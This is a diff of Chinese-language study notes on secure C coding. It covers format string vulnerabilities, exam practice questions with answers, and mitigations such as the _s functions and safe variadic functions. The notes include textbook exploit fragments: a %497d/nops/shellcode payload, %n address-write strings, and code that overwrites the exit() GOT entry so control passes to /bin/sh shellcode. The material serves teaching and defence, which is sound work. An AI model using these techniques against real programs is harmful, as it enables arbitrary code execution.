-(i = va_arg(marker, int)) != -1; count++)
-sum += i;
-va_end(marker); 
-return(sum ? (sum / count) : 0);
+    int i, count, sum;
+    va_list marker;
+    // Unix System V的宏（定义于varargs.h中）的运作方式稍微不同于ANSI标准参数
+    va_start(marker);
+    for (sum = count = 0;
+        (i = va_arg(marker, int)) != -1; count++)
+        sum += i;
+    va_end(marker);
+    return(sum ? (sum / count) : 0);
 }
 ~~~
 
@@ -3403,16 +3596,17 @@ return(sum ? (sum / count) : 0);
 
 ***1. 缓冲区溢出***：向字符数组中写入数据的格式化输出函数，会假定存在任意长度的缓冲区，从而导致它们易于造成缓冲区溢出。
 
-**〔练习与考试〕** 考试练习题：
-
-缓冲区溢出漏洞，发生于将%s替换成用户提供的字符串user（可能是恶意数据）时。
+**〔练习与考试〕考试练习题：**
 
 ~~~cpp
 char buffer[512];
 sprintf(buffer, "Wrong command: %s\n", user)
 ~~~
 
-**〔练习与考试〕** 因使用sprintf()所导致的缓冲区溢出漏洞，该漏洞发生于将转换指示符%s替换成用户提供的字符串。任何长度大于495字节的字符串都会导致越界写（512字节-16个字符字节-1个空字节）。
+> [!answer]- 原文解析
+> 缓冲区溢出漏洞，发生于将%s替换成用户提供的字符串user（可能是恶意数据）时。
+>
+> **〔练习与考试〕** 因使用sprintf()所导致的缓冲区溢出漏洞，该漏洞发生于将转换指示符%s替换成用户提供的字符串。任何长度大于495字节的字符串都会导致越界写（512字节-16个字符字节-1个空字节）。
 
 ### 2. 可伸展的缓冲区
 
@@ -3421,13 +3615,13 @@ sprintf(buffer, "Wrong command: %s\n", user)
 ~~~c
 char outbuf[512];
 char buffer[512];
-sprintf(buffer,"ERR Wrong command: %.400s",user);
+sprintf(buffer, "ERR Wrong command: %.400s", user);
 sprintf(outbuf, buffer); // 栈溢出，控制权转移给shellcode
 ~~~
 
-sprintf(buffer,"ERR Wrong command: %.400s",user)：sprintf()调用并不会被直接利用，因为转换指示符%.400s限制了仅能写入400字节。
+`sprintf(buffer,"ERR Wrong command: %.400s",user)`：sprintf()调用并不会被直接利用，因为转换指示符%.400s限制了仅能写入400字节。
 
-sprintf(outbuf, buffer)：同样的调用可被用于间接地攻击第4行中的sprintf()调用。例如用户通过使用下述值：
+`sprintf(outbuf, buffer)`：同样的调用可被用于间接地攻击第4行中的sprintf()调用。例如用户通过使用下述值：
 
 %497d\x3c\xd3\xff\xbf<nops><shellcode>，在第3行调用的sprintf()直接将该字符串插入缓冲区。然后这个缓冲区数组将被作为格式字符串参数传递给在第4行被第二次调用的sprintf()。
 
@@ -3440,7 +3634,9 @@ sprintf(outbuf, buffer)：同样的调用可被用于间接地攻击第4行中�
 ***3. 输出流***：将结果输出到流而不是输出到文件中的格式化输出函数（例如printf())也可能会导致格式字符串漏洞。
 
 ~~~cpp
-int func(char *user){printf(user);}
+int func(char *user) {
+    printf(user);
+}
 ~~~
 
 如果用户能够部分或者全部控制用户参数，那这个程序就会被利用从而导致程序崩溃、查看栈内容、查看内存内容或覆写内存。
@@ -3450,7 +3646,7 @@ int func(char *user){printf(user);}
 **4.1** 格式字符串漏洞通常是在程序崩溃的时候才被发现。  
 **4.2** 在UNIX系统中，存取无效的指针会引起进程收到SIGSEGV信号。除非能够捕捉并处理，否则程序将会非正常终止并导致核心转储。与之类似，在Windows中读取一个未映射的地址将会导致系统的一般保护错误并导致程序非正常终止。
 
-**4.3** ==（多次考）== 当用printf("%s%s%s%s%s%s%s%s%s%s%s%s")格式字符串调用格式化输出函数时，就会触发无效指针存取或未映射的地址读取。转换指示符%s显示执行栈上相应参数所指定的地址的内存。由于在这个例子中没有提供字符串参数，因此printf()可以读取栈中任意内存位置，直到格式字符串耗尽或者遇到一个无效指针或未映射地址为止。
+**4.3** ==（多次考）== 当用`printf("%s%s%s%s%s%s%s%s%s%s%s%s")`格式字符串调用格式化输出函数时，就会触发无效指针存取或未映射的地址读取。转换指示符%s显示执行栈上相应参数所指定的地址的内存。由于在这个例子中没有提供字符串参数，因此printf()可以读取栈中任意内存位置，直到格式字符串耗尽或者遇到一个无效指针或未映射地址为止。
 
 ***5. 查看栈内容***：攻击者还可以利用格式化输出函数来检查内存的内容。
 
@@ -3493,7 +3689,7 @@ int func(char *user){printf(user);}
 ### 7. 覆写内存
 
 **7.1** 格式化输出函数之所以具有特别的危险性是因为大多数程序员还没有意识到其破坏力。在那些整型值和地址具有同样大小平台上，向任意地址写入整型值的能力可被用于在受害系统上执行任意的代码。最初转换指示符%n是用来帮助排列格式化输出字符串的。它将字符数目成功地输出到以参数的形式提供的整数地址中。  
-**7.2** 例如，在执行下面的代码片断后：int i;printf("hello%n\n", (int *)&i);变量i被赋值为5，因为在遇到转换指示符%n之前一共写入了5个字符（hello）。通过使用转换指示符%n ，攻击者可以向指定地址中写入一个整数值。为了利用这个安全缺陷，攻击者需要向任意一个地址中写入－个任意值。  
+**7.2** 例如，在执行下面的代码片断后：`int i;printf("hello%n\n", (int *)&i);`变量i被赋值为5，因为在遇到转换指示符%n之前一共写入了5个字符（hello）。通过使用转换指示符%n ，攻击者可以向指定地址中写入一个整数值。为了利用这个安全缺陷，攻击者需要向任意一个地址中写入－个任意值。  
 **7.3 调用**：printf("\xdc\xf5\x42\x01%08x.%08x.%08x%n”);将代表输出字符个数的整数值写入地址0x0142f5d中。
 
 写入的值（28）等于8字符宽的十六进制域（乘以3）的值加上4个地址字节的值。攻击者用某些shellcode的地址来覆写地址。
@@ -3508,7 +3704,12 @@ printf("%10u%n", 1, &i); /* i = 10 */
 printf("%100u%n", 1, &i); /* i = 100 */
 ~~~
 
-每一个格式字符串都耗用两个参数：转换指示符%u所使用的整数值、输出的字符个数问你第三行输出的i用十六进制表示为：64
+每一个格式字符串都耗用两个参数：转换指示符%u所使用的整数值、输出的字符个数
+
+**问你第三行输出的i用十六进制表示为：**
+
+> [!answer]- 原文参考答案
+> 64
 
 **7.5** 在大多数复杂指令集计算机架构中，可以按如下方式写一个任意的地址：写入4个字节、递增该地址、写入另外4个字节。
 
@@ -3533,9 +3734,6 @@ strcat(format, "\xdf\xf5\x42\x01");
 // 第3579行在与转换规范%u对应的格式字符串中插入了哑整型参数。
 // 第46810行指定了一个值序列，后者是用利用代码的地址去覆写0x0142f5dc
 //（栈上的一个返回地址）处的地址所必需的。
-~~~
-
-~~~c
 for (i=0; i < 61; i++) {
 strcat(format, "%x");}
 //第11~13行写入适当数目的%x转换规范，将参数指针步进到格式字符串的起点以及第一个哑整数/地址对。
@@ -3575,9 +3773,6 @@ if (width_field < 10) width_field += 0x100;
 sprintf(buffer, "%%%du%%n", width_field);
 strcat(format, buffer);
 // 练习题只给到这里，问代码作用，覆写一个地址的第一个字节
-~~~
-
-~~~c
 second byte
 write_byte = 0x3fA;
 already_written += width_field;
@@ -3635,23 +3830,24 @@ strcat(format, buffer);
 ~~~c
 #include <stdio.h>
 #include <string.h>
+
 int main(int argc, char * argv[]) {
-static unsigned char shellcode[1024] = 
-"\x90\x09\x09\x09\x09\x09/bin/sh"; // 静态变量向数据段中插入一个shellcode
-int i;
-unsigned char format_str[1024];
-strcpy(format_str, "\xaa\xaa\xaa\xaa");
-strcat(format_str, "\xb4\x9b\x04\x08"); 
-// exit()函数的GOT入口的地址被连接到格式字符串
-strcat(format_str, "\xcc\xcc\xcc\xcc");
-strcat(format_str, "\xb6\x9b\x04\x08");
-// 该地址被+2后也连接到格式字符串
-for (i=0; i < 3; i++) {
-strcat(format_str, "%x");
-}
-/* code to write address goes here */
-printf(format_str);
-exit(0); // 当调用exit()终止程序时，控制权会移交给shellcode
+    static unsigned char shellcode[1024] =
+    "\x90\x09\x09\x09\x09\x09/bin/sh"; // 静态变量向数据段中插入一个shellcode
+    int i;
+    unsigned char format_str[1024];
+    strcpy(format_str, "\xaa\xaa\xaa\xaa");
+    strcat(format_str, "\xb4\x9b\x04\x08");
+    // exit()函数的GOT入口的地址被连接到格式字符串
+    strcat(format_str, "\xcc\xcc\xcc\xcc");
+    strcat(format_str, "\xb6\x9b\x04\x08");
+    // 该地址被+2后也连接到格式字符串
+    for (i = 0; i < 3; i++) {
+        strcat(format_str, "%x");
+    }
+    /* code to write address goes here */
+    printf(format_str);
+    exit(0); // 当调用exit()终止程序时，控制权会移交给shellcode
 }
 ~~~
 
@@ -3667,26 +3863,26 @@ exit(0); // 当调用exit()终止程序时，控制权会移交给shellcode
 
 ~~~c
 int i, j, k = 0;
-printf("%4$5u%3$n%5$5u%2$n%6$5u%1$n\n",&k,&j,&i,5,6,7);
-printf("i=%d,j=%d,k=%d\n",i,j,k);
+printf("%4$5u%3$n%5$5u%2$n%6$5u%1$n\n", &k, &j, &i, 5, 6, 7);
+printf("i=%d,j=%d,k=%d\n", i, j, k);
 /*
 Output:
 5 6 7
-i=5,j=10,k=15（练习题问输出）
+i = 5, j = 10, k = 15（练习题问输出）
 */
-printf("%4$5u%3$n%5$5u%2$n%6$5u%1$n\n",&k,&j,&i,5,6,7);
-printf("i=%d,j=%d,k=%d\n",i,j,k);
+printf("%4$5u%3$n%5$5u%2$n%6$5u%1$n\n", &k, &j, &i, 5, 6, 7);
+printf("i=%d,j=%d,k=%d\n", i, j, k);
 ~~~
 
 对printf()函数的调用导致以5个字符的列宽将值567打印出来。printf()打印出赋给变量i,j,k的值，这些值代表了在上一次调用printf()的基础上输出计数器的增加值。
 
-第一个转换规范`%4$5u`：获得第4个参数（即常量5），并将输出格式化为无符号的十进制整数，宽度为5。
+1. 第一个转换规范`%4$5u`：获得第4个参数（即常量5），并将输出格式化为无符号的十进制整数，宽度为5。
 
-第二个转换规范`%3$n`：将当前输出计数器的值（5）写到第三个参数(&i)所指定的地址。
+2. 第二个转换规范`%3$n`：将当前输出计数器的值（5）写到第三个参数(&i)所指定的地址。
 
-`%5$5u`的作用：获得第5个参数（即常量6），并将输出格式化为无符号的十进制整数，宽度为5。
+3. `%5$5u`的作用：获得第5个参数（即常量6），并将输出格式化为无符号的十进制整数，宽度为5。
 
-`%1$n`的作用：将当前输出计数器的值（7）写到第一个参数(&k)所指定的地址。
+4. `%1$n`的作用：将当前输出计数器的值（7）写到第一个参数(&k)所指定的地址。
 
 ## 6.6 缓解策略
 
@@ -3701,21 +3897,22 @@ printf("i=%d,j=%d,k=%d\n",i,j,k);
 ~~~cpp
 #include <stdio.h>
 #include <string.h>
+
 int main(int argc, char * argv[]) {
-int x, y;
-static char format[256] = "%d * %d = ";
-x = atoi(argv[1]);
-y = atoi(argv[2]);
-if (strcmp(argv[3], "hex") == 0) {
-// 使用第三个参数来指示程序如何对结果进行格式化。
-// 如果是字符串“hex”，那么将%x将结果显示为16进制，否则将%d将结果显示为10进制。
-strcat(format, "0x%x\n");
-}
-else {
-strcat(format, "%d\n");
-}
-printf(format, x, y, x * y);
-exit(0);
+    int x, y;
+    static char format[256] = "%d * %d = ";
+    x = atoi(argv[1]);
+    y = atoi(argv[2]);
+    if (strcmp(argv[3], "hex") == 0) {
+        // 使用第三个参数来指示程序如何对结果进行格式化。
+        // 如果是字符串“hex”，那么将%x将结果显示为16进制，否则将%d将结果显示为10进制。
+        strcat(format, "0x%x\n");
+    }
+    else {
+        strcat(format, "%d\n");
+    }
+    printf(format, x, y, x * y);
+    exit(0);
 }
 ~~~
 
@@ -3731,7 +3928,7 @@ exit(0);
 
 ### 3. ISO/IEC WDTR 24731
 
-**〔练习〕** **3.1 具有增强的安全性的函数**：fprintf_s(),printf_s(),snprintf_s(),sprintf(),vfprintf_s(),vprintf_s(),vsnprintf_s(),vsprintf_s
+**〔练习〕** **3.1 具有增强的安全性的函数**：`fprintf_s(),printf_s(),snprintf_s(),sprintf(),vfprintf_s(),vprintf_s(),vsnprintf_s(),vsprintf_s`
 
 **3.2 〔练习与考试〕** 这些格式化输出函数有着不带_s后缀的原型对应物：不支持格式转换指示符%n；并且如果指针为空的话，它们将其视作约束违例；格式字符串无效。无法防止格式字符串漏洞，这些漏洞使程序崩溃，或被用于查看内存内容。
 
@@ -3742,25 +3939,23 @@ exit(0);
 
 ~~~cpp
 #include <stdio.h>
+
 int main(int argc, char * argv[]) {
-char filename[256];
-FILE *f;
-char format[256];
-~~~
+    char filename[256];
+    FILE *f;
+    char format[256];
 
-~~~cpp
-fscanf(stdin, "%s", filename); // 这个程序容易造成缓冲区溢出// 从stdin读入一个文件名并尝试打开该文件
-~~~
+    fscanf(stdin, "%s", filename); // 这个程序容易造成缓冲区溢出
+    // 从stdin读入一个文件名并尝试打开该文件
+    f = fopen(filename, "r"); /* read only */
+    if (f == NULL) {
+        sprintf(format, "Error opening file %s\n", filename);
+        // 格式字符串则可能会被利用
+        fprintf(stderr, format); // 如果打开失败的话会打印一条错读信息
+        exit(-1);
+    }
 
-~~~cpp
-f = fopen(filename, "r"); /* read only */
-if (f == NULL) {
-sprintf(format, "Error opening file %s\n", filename);
-// 格式字符串则可能会被利用
-fprintf(stderr, format); // 如果打开失败的话会打印一条错读信息
-exit(-1);
-}
-fclose(f);
+    fclose(f);
 }
 ~~~
 
@@ -3769,18 +3964,20 @@ fclose(f);
 ~~~cpp
 #include <iostream>
 #include <fstream>
+
 using namespace std;
+
 int main(int argc, char * argv[]) {
-string filename;
-ifstream ifs;
-cin >> filename;
-ifs.open(filename.c_str());
-if (ifs.fail()) {
-cerr << "Error opening " << filename
-<< endl;
-exit(-1);
-}
-ifs.close();
+    string filename;
+    ifstream ifs;
+    cin >> filename;
+    ifs.open(filename.c_str());
+    if (ifs.fail()) {
+        cerr << "Error opening " << filename
+            << endl;
+        exit(-1);
+    }
+    ifs.close();
 }
 ~~~
 
@@ -3816,48 +4013,50 @@ ifs.close();
 **8.2** 通过传递一个终止参数来判断实参什么时候被用尽是不可能的。ANSI变参函数机制允许任意数据作为参数传递。传递参数的数量给可变函数作为参数。  
 **8.3 安全的变参函数实现**
 
-**〔练习〕** 练习题：
+**〔练习〕练习题：**
 
 ~~~cpp
-#define va_start(ap,v) 
-(ap=(va_list)_ADDRESSOF(v)+_INTSIZEOF(v)); \
-int va_count = va_arg(ap, int)
+#define va_start(ap,v)
+    (ap = (va_list)_ADDRESSOF(v)+_INTSIZEOF(v)); \
+    int va_count = va_arg(ap, int)
+
 #define va_arg(ap,t) \
-(*(t *)((ap+=_INTSIZEOF(t))-_INTSIZEOF(t))); \ 
-if(va_count-- == 0) abort();
+    (*(t *)((ap += _INTSIZEOF(t))-_INTSIZEOF(t))); \
+    if (va_count-- == 0) abort();
+
 int main(int argc, char * argv[]) {
-int av = -1;
-av = average(5, 6, 7, 8, -1); 
-av = average(5, 6, 7, 8); 
-return 0;
+    int av = -1;
+    av = average(5, 6, 7, 8, -1);
+    av = average(5, 6, 7, 8);
+    return 0;
 }
 ~~~
 
 `#define va_start(ap,v)`：va_start()宏被展开以初始化存储变参个数的变量va_count
 
-**〔练习〕** (\*(t \*)((ap+=_INTSIZEOF(t))-_INTSIZEOF(t)));\:展开了va_arg()宏，每次调用它的时候变量va_count都会减1。
+**〔练习〕** `(*(t *)((ap+=_INTSIZEOF(t))-_INTSIZEOF(t)));`：展开了va_arg()宏，每次调用它的时候变量va_count都会减1。
 
-if(va_count-- == 0) abort()：当va_count等于零时如果再需要参数，则函数失败。当va_arg()函数用尽所有的参数时就非正常终止了。
+`if(va_count-- == 0) abort()`：当va_count等于零时如果再需要参数，则函数失败。当va_arg()函数用尽所有的参数时就非正常终止了。
 
-**〔练习〕** av = average(5, 6, 7, 8, -1)：works。第一次调用average()的时候，由于函数选用了参数为-1作为终止条件，所以执行成功。
+**〔练习〕** `av = average(5, 6, 7, 8, -1)`：works。第一次调用average()的时候，由于函数选用了参数为-1作为终止条件，所以执行成功。
 
-av = average(5, 6, 7, 8)：fails。用户忘记将-1作为参数传给函数。
+`av = average(5, 6, 7, 8)`：fails。用户忘记将-1作为参数传给函数。
 
 **8.4 安全的变参函数绑定**
 
-~~~asm
+~~~c
 av = average(5, 6, 7, 8); // fails
-push 8
-push 7
-push 6
-push 4 // 4 var args (and 1 fixed)，包含变参个数的附加参数被插入到第4行
 ~~~
 
 ~~~asm
-push 5 
-call average
-add esp, 14h
-mov dword ptr [av], eax
+push   8
+push   7
+push   6
+push   4 // 4 var args (and 1 fixed)，包含变参个数的附加参数被插入到第4行
+push   5
+call   average
+add    esp, 14h
+mov    dword ptr [av], eax
 // 一个汇编语言指令的例子，这是第6行调用average()函数所需生成的指令，以便处理修改后的变参函数实现
 ~~~
 
@@ -3886,10 +4085,10 @@ mov dword ptr [av], eax
 **12.2** 传递给可变参数函数的参数个数可以通过检查函数的参数修正值进行确定。例如由于栈修正值是4，很明显只有一个参数被传递给了printf()。
 
 ~~~asm
-lea eax, [ebp+10h]
-push eax
-call printf
-add esp, 4
+lea    eax, [ebp+10h]
+push   eax
+call   printf
+add    esp, 4
 ~~~
 
 > [!summary] 📔总结：
